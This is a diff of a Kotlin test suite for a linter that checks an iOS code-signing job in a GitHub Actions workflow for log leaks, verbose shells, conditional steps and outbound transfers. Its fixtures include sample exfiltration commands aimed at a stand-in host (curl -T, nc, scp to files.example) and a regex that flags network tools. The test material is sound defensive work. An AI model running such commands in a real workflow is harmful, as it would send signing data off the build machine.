@@ -79,13 +79,22 @@ class WorkflowRulesTest {
                 "sign: signing tool not logged to a file: keychain initialize",
                 "sign: signing tool not logged to a file: app-store-connect publish --path \"\$ipa\"",
                 "sign: signing tool not logged to a file: /usr/bin/codesign --force --sign - KJB.app",
+                "sign: signing tool not logged to a file: codesign --display --entitlements signed.plist --xml KJB.app >> \"\$log\" 2>&1",
                 "sign: an action besides download-artifact: actions/checkout",
                 "sign: an action besides download-artifact: actions/upload-artifact",
+                "sign: has outputs",
+                "sign: a step on a condition, so maybe after a failure",
+                "sign: writes to the summary, an output or a note",
+                "sign: tee, or a shell or a tool that prints more",
+                "sign: names the log: codesign --display --entitlements signed.plist --xml KJB.app >> \"\$log\" 2>&1",
+                "sign: names the log: cat \"\$log\" | tee -a \"\$GITHUB_STEP_SUMMARY\"",
+                "sign: sends something: curl -T signed.plist https://files.example",
                 "jobs besides build and sign: test",
                 "secret in run text",
                 "brew install",
                 "pip install without --require-hashes",
                 "set -x",
+                "shell -v or -x",
                 "CODE_SIGNING_ALLOWED=NO",
             ),
             broken(BAD),
@@ -95,22 +104,45 @@ class WorkflowRulesTest {
     @Test
     fun `the sign job hands on nothing of its log`() {
         val steps = mapOf(
-            "- run: cat \"\$RUNNER_TEMP/sign.log\"" to listOf("sign: reads the log: cat \"\$RUNNER_TEMP/sign.log\""),
-            "- run: keychain add-certificates 2>&1 | tee -a \"\$log\"" to listOf(
+            "keychain add-certificates 2>&1 | tee -a \"\$log\"" to listOf(
                 "sign: signing tool not logged to a file: keychain add-certificates 2>&1 | tee -a \"\$log\"",
                 "sign: tee, or a shell or a tool that prints more",
-                "sign: reads the log: keychain add-certificates 2>&1 | tee -a \"\$log\"",
+                "sign: names the log: keychain add-certificates 2>&1 | tee -a \"\$log\"",
             ),
+            // A line of its own for each word a rule looks for, which breaks that rule alone.
+            *listOf(
+                "cat \"\$RUNNER_TEMP/sign.log\"", "cat \"\$log\"", "cat \"\${log}\"", "cat /var/tmp/codemagic.log", "cat ~/Library/Logs/a.txt",
+                "grep -oE '.*' \"\$log\" | sort -u", "grep -oE 'TeamIdentifier|Name' \"\$log\" | sort -u", "codes='.*'", "log=/dev/stdout", "echo a >> \"\$log\" 2>&1",
+            ).map { it to listOf("sign: names the log: $it") }.toTypedArray(),
+            *listOf("curl -T a https://files.example", "wget https://files.example", "nc files.example 80 < a", "scp a files.example:")
+                .map { it to listOf("sign: sends something: $it") }.toTypedArray(),
+            *listOf("keychain list", "app-store-connect profiles list", "codesign --display a", "security cms -D -i a", "xcodebuild -exportArchive", "codesign --display a >> \"\$out\" 2>&1")
+                .map { it to listOf("sign: signing tool not logged to a file: $it") }.toTypedArray(),
+            *listOf("echo a >> \"\$GITHUB_STEP_SUMMARY\"", "echo a >> \"\$GITHUB_OUTPUT\"", "echo a >> \"\$GITHUB_ENV\"", "echo '::notice::a'", "echo '::warning::a'", "echo '::error::a'", "echo '::debug::a'")
+                .map { it to listOf("sign: writes to the summary, an output or a note") }.toTypedArray(),
+            *listOf("echo a | tee b", "set -ev", "set -o verbose", "bash -ev a", "sh -ev a", "zsh -ev a", "a --verbose", "a -vv", "a --log-stream")
+                .map { it to listOf("sign: tee, or a shell or a tool that prints more") }.toTypedArray(),
+        )
+        assertEquals(steps, steps.mapValues { broken("$GOOD\n      - run: ${it.key}") })
+    }
+
+    @Test
+    fun `no step of the sign job uploads or runs on a condition or in a shell that prints its commands`() {
+        val steps = mapOf(
             "- uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9\n        with:\n          path: sign.log" to listOf(
                 "artifact upload not build's one-day archive: sign",
                 "sign: an action besides download-artifact: actions/upload-artifact",
             ),
-            "- run: echo \"\$team\" >> \"\$GITHUB_STEP_SUMMARY\"" to listOf("sign: writes to the summary, an output or a note"),
-            "- if: failure()\n        run: echo failed" to listOf("sign: a step on a condition, so maybe after a failure"),
-            "- run: cat /var/tmp/codemagic.log" to listOf("sign: reads the log: cat /var/tmp/codemagic.log"),
-            "- run: curl -T export.plist https://files.example" to listOf("sign: sends something: curl -T export.plist https://files.example"),
+            "- if: failure()\n        run: echo a" to listOf("sign: a step on a condition, so maybe after a failure"),
+            "- continue-on-error: true\n        run: echo a" to listOf("sign: a step on a condition, so maybe after a failure"),
+            "- shell: bash -v {0}\n        run: echo a" to listOf("shell -v or -x"),
+            "- run: echo a\n        shell: sh -ex {0}" to listOf("shell -v or -x"),
+            "- run: echo a\n        shell: bash -o verbose {0}" to listOf("shell -v or -x"),
         )
         assertEquals(steps, steps.mapValues { broken("$GOOD\n      ${it.key}") })
+        val defaults = "defaults:\n  run:\n    shell: bash -v {0}"
+        assertEquals(listOf("shell -v or -x"), broken("$defaults\n$GOOD"))
+        assertEquals(listOf("shell -v or -x"), broken(GOOD.replace("    environment: testflight", "    environment: testflight\n${defaults.prependIndent("    ")}")))
     }
 
     @Test
@@ -175,7 +207,7 @@ class WorkflowRulesTest {
         if (stepsOf(job).any { Regex("""(?m)^\s+(- )?(if|continue-on-error):""").containsMatchIn(it) }) add("a step on a condition, so maybe after a failure")
         if (Regex("""GITHUB_(STEP_SUMMARY|OUTPUT|ENV)|::(notice|warning|error|debug)""").containsMatchIn(run)) add("writes to the summary, an output or a note")
         if (Regex("""\btee\b|\b(bash|set)\s+-\w*v|--verbose|(?m:(^|\s)-v+(\s|$))|--log-stream""").containsMatchIn(run)) add("tee, or a shell or a tool that prints more")
-        run.lines().map { it.trim() }.filter { LOG.containsMatchIn(it.replace(LOG_WRITTEN, "")) && !LOG_CODES.matches(it) }.forEach { add("reads the log: $it") }
+        run.lines().map { it.trim() }.filter { LOG.containsMatchIn(it.replace(LOG_WRITTEN, "")) && !LOG_CODES.matches(it) }.forEach { add("names the log: $it") }
         run.lines().map { it.trim() }.filter { Regex("""\b(curl|wget|nc|scp)\b""").containsMatchIn(it) }.forEach { add("sends something: $it") }
     }
 
@@ -283,6 +315,13 @@ class WorkflowRulesTest {
         val LOG_WRITTEN = Regex("""^log="\${'$'}RUNNER_TEMP/sign\.log"$|>> "\${'$'}log" 2>&1""")
         val LOG_CODES = Regex("""grep -oE (['"]).*\1 "\${'$'}log" \|( tr -d "'\\"" \|)? sort -u""")
 
+        /** The lines that search Apple's code words out of the log, as ios.yml has them: a new word is a change in both. */
+        val LOG_READ = listOf(
+            """grep -oE 'ITMS-[0-9]+|errSec[A-Za-z]+|Domain=[A-Za-z.]+ Code=-?[0-9]+|\*\* [A-Z ]+ FAILED \*\*' "${'$'}log" | sort -u""",
+            """codes='ENTITY_ERROR|ENTITY_INVALID|ENTITY_UNPROCESSABLE|STATE_ERROR|PARAMETER_ERROR|PATH_ERROR|FORBIDDEN|FORBIDDEN_ERROR|NOT_AUTHORIZED|NOT_FOUND|METHOD_NOT_ALLOWED|CONFLICT|RATE_LIMIT_EXCEEDED|UNEXPECTED_ERROR|INTERNAL_ERROR'""",
+            """grep -oE "['\"](${'$'}codes)(\.[A-Z_]+)*['\"]" "${'$'}log" | tr -d "'\"" | sort -u""",
+        )
+
         val GOOD = """
             |on:
             |  push:
@@ -320,16 +359,17 @@ class WorkflowRulesTest {
             |          step() {
             |            name=${'$'}1
             |            shift
-            |            if "${'$'}@" >> "${'$'}log" 2>&1; then echo "${'$'}name: pass"; else
-            |              grep -oE 'ITMS-[0-9]+' "${'$'}log" | sort -u
-            |              grep -oE "['\"](${'$'}codes)['\"]" "${'$'}log" | tr -d "'\"" | sort -u
+            |            if "${'$'}@" >> "${'$'}log" 2>&1; then
+            |              echo "${'$'}name: pass"
+            |            else
+            ${LOG_READ.joinToString("\n") { "|              $it" }}
             |              exit 1
             |            fi
             |          }
             |          step keychain keychain initialize
             |          echo '<key>method</key><string>app-store-connect</string>' > export.plist
             |          step export xcodebuild -exportArchive -archivePath KJB.xcarchive
-            |          codesign --display --entitlements signed.plist --xml KJB.app >> "${'$'}log" 2>&1
+            |          step entitlements codesign --display --entitlements signed.plist --xml KJB.app
             |          step get-task-allow test "${'$'}(plutil -extract get-task-allow raw signed.plist || echo absent)" != true
             |          step upload app-store-connect publish --path KJB.ipa
         """.trimMargin()
@@ -359,6 +399,8 @@ class WorkflowRulesTest {
             |          retention-days: 7
             |  sign:
             |    permissions: {}
+            |    outputs:
+            |      team: KJB
             |    steps:
             |      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
             |      - run: |
@@ -368,6 +410,11 @@ class WorkflowRulesTest {
             |          /usr/bin/codesign --force --sign - KJB.app
             |          codesign --display --entitlements signed.plist --xml KJB.app >> "${'$'}log" 2>&1
             |          test "${'$'}(plutil -extract get-task-allow raw signed.plist)" = false
+            |      - if: failure()
+            |        shell: bash -v {0}
+            |        run: |
+            |          cat "${'$'}log" | tee -a "${'$'}GITHUB_STEP_SUMMARY"
+            |          curl -T signed.plist https://files.example
             |      - uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
             |  test:
             |    env:
